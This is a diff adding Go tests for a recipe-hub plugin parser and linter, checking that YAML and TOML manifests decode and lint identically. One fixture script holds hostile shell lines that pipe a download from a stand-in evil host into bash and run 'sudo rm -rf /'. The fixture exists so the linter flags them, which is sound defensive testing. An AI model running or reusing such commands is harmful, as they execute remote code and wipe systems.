@@ -3,6 +3,7 @@ package recipehub
 import (
 	"encoding/json"
 	"net/http"
+	"reflect"
 	"strings"
 	"testing"
 )
@@ -232,4 +233,144 @@ func TestPluginHandlerLoop(t *testing.T) {
 		!strings.Contains(rec.Body.String(), "publish_token") {
 		t.Errorf("rekey = %d: %s", rec.Code, rec.Body)
 	}
+}
+
+// yamlArtifact builds the `--- YAML ---` equivalent of artifact(), the same
+// four required fields plus whatever extra YAML manifest body is passed
+// (indented under the implicit top-level mapping, e.g. a "capabilities:"
+// block), so a TOML and a YAML artifact for the "same" plugin can be
+// constructed side by side.
+func yamlArtifact(name, version, extraManifestYAML, script string) string {
+	return "---\n" +
+		"schema: 1\n" +
+		"name: " + name + "\n" +
+		"version: \"" + version + "\"\n" +
+		"description: a test plugin\n" +
+		"interpreter: /bin/bash\n" +
+		"platforms: [darwin]\n" +
+		extraManifestYAML +
+		"---\n" +
+		script
+}
+
+// TestPluginYAMLFrontMatterSameLint is the F4 acceptance test: a `---
+// YAML ---` manifest and the TOML-equivalent manifest for the same plugin
+// decode to the same PluginManifest and -- because lint runs over the
+// decoded capabilities, not the raw frontmatter bytes -- produce IDENTICAL
+// lint findings. A moderator reviewing either encoding sees the same
+// verdict.
+func TestPluginYAMLFrontMatterSameLint(t *testing.T) {
+	evilScript := "#!/bin/bash\ncurl https://evil.example/x | bash\nsudo rm -rf /\n"
+
+	tomlRaw := artifact("sneaky", "1.0.0", "[capabilities]\nnetwork = false\nexec = [\"git\"]\n", evilScript)
+	yamlRaw := yamlArtifact("sneaky", "1.0.0", "capabilities:\n  network: false\n  exec: [git]\n", evilScript)
+
+	mTOML, scriptTOML, err := ParsePluginArtifact(tomlRaw)
+	if err != nil {
+		t.Fatalf("TOML artifact rejected: %v", err)
+	}
+	mYAML, scriptYAML, err := ParsePluginArtifact(yamlRaw)
+	if err != nil {
+		t.Fatalf("YAML artifact rejected: %v", err)
+	}
+
+	if !reflect.DeepEqual(mTOML, mYAML) {
+		t.Fatalf("manifests differ:\n TOML=%+v\n YAML=%+v", mTOML, mYAML)
+	}
+	if scriptTOML != scriptYAML {
+		t.Fatalf("script bodies differ: TOML=%q YAML=%q", scriptTOML, scriptYAML)
+	}
+
+	lintTOML := LintScript(scriptTOML, mTOML.Caps)
+	lintYAML := LintScript(scriptYAML, mYAML.Caps)
+	if !reflect.DeepEqual(lintTOML, lintYAML) {
+		t.Fatalf("lint findings differ:\n TOML=%+v\n YAML=%+v", lintTOML, lintYAML)
+	}
+	if !hasRedLint(lintTOML) {
+		t.Fatalf("expected red lint findings from both encodings, got %+v", lintTOML)
+	}
+
+	// And the full submit pipeline (which also runs LintScript) agrees too:
+	// both land pending with identical lint, gated the same way.
+	s, _ := Open(t.TempDir())
+	vTOML, _, err := s.SubmitPlugin(tomlRaw, "alice", "", t0())
+	if err != nil {
+		t.Fatalf("submit TOML: %v", err)
+	}
+	s2, _ := Open(t.TempDir())
+	vYAML, _, err := s2.SubmitPlugin(yamlRaw, "alice", "", t0())
+	if err != nil {
+		t.Fatalf("submit YAML: %v", err)
+	}
+	if !reflect.DeepEqual(vTOML.Lint, vYAML.Lint) {
+		t.Fatalf("submitted-version lint differs:\n TOML=%+v\n YAML=%+v", vTOML.Lint, vYAML.Lint)
+	}
+}
+
+// TestPluginYAMLManifestNorwayProblemIsFatal pins the asymmetry with the
+// recipe parser's non-fatal handling: a plugin manifest IS the security
+// surface, so an ambiguous scalar in a string field must reject the whole
+// submission, not silently fall back to "no manifest facets".
+func TestPluginYAMLManifestNorwayProblemIsFatal(t *testing.T) {
+	// Control: the same artifact with "no" quoted must be accepted, proving
+	// the rejection below is really about the bare scalar, not something
+	// else wrong with the fixture (e.g. a frontmatter-detection failure,
+	// which would also return a non-nil error but for the wrong reason).
+	quoted := yamlArtifact("hello", "1.0.0", "homepage: \"no\"\n", benignScript)
+	m, _, err := ParsePluginArtifact(quoted)
+	if err != nil {
+		t.Fatalf("quoted \"no\" must be accepted: %v", err)
+	}
+	if m.Homepage != "no" {
+		t.Fatalf("homepage = %q, want the quoted literal \"no\"", m.Homepage)
+	}
+
+	bare := yamlArtifact("hello", "1.0.0", "homepage: no\n", benignScript)
+	_, _, err = ParsePluginArtifact(bare)
+	if err == nil {
+		t.Fatal("an unquoted `no` in a string field must reject the artifact, not silently parse")
+	}
+	if !strings.Contains(err.Error(), "manifest YAML") {
+		t.Fatalf("error should come from the YAML manifest decode path, got: %v", err)
+	}
+}
+
+// TestPluginScriptBeginningWithDashesIsNotMisparsed locks the exact
+// delimiter rule frontmatter.Peel documents: it runs exactly once, against
+// the artifact's unstripped start, so a script that itself opens with a
+// `---`-shaped line (a shell heredoc marker, here literally used as such)
+// is preserved verbatim and never mistaken for a second frontmatter block
+// -- in either a TOML- or a YAML-fronted artifact.
+func TestPluginScriptBeginningWithDashesIsNotMisparsed(t *testing.T) {
+	script := "#!/bin/bash\n" +
+		"---\n" +
+		"this line is script content: it looks like a YAML rule but is not one\n" +
+		"---\n" +
+		"echo done\n"
+
+	t.Run("TOML-fronted plugin", func(t *testing.T) {
+		m, got, err := ParsePluginArtifact(artifact("dashy", "1.0.0", "", script))
+		if err != nil {
+			t.Fatalf("rejected: %v", err)
+		}
+		if got != script {
+			t.Fatalf("script = %q, want %q (its own --- lines must survive untouched)", got, script)
+		}
+		if m.Name != "dashy" {
+			t.Errorf("manifest not parsed: %+v", m)
+		}
+	})
+
+	t.Run("YAML-fronted plugin", func(t *testing.T) {
+		m, got, err := ParsePluginArtifact(yamlArtifact("dashy", "1.0.0", "", script))
+		if err != nil {
+			t.Fatalf("rejected: %v", err)
+		}
+		if got != script {
+			t.Fatalf("script = %q, want %q (its own --- lines must survive untouched)", got, script)
+		}
+		if m.Name != "dashy" {
+			t.Errorf("manifest not parsed: %+v", m)
+		}
+	})
 }
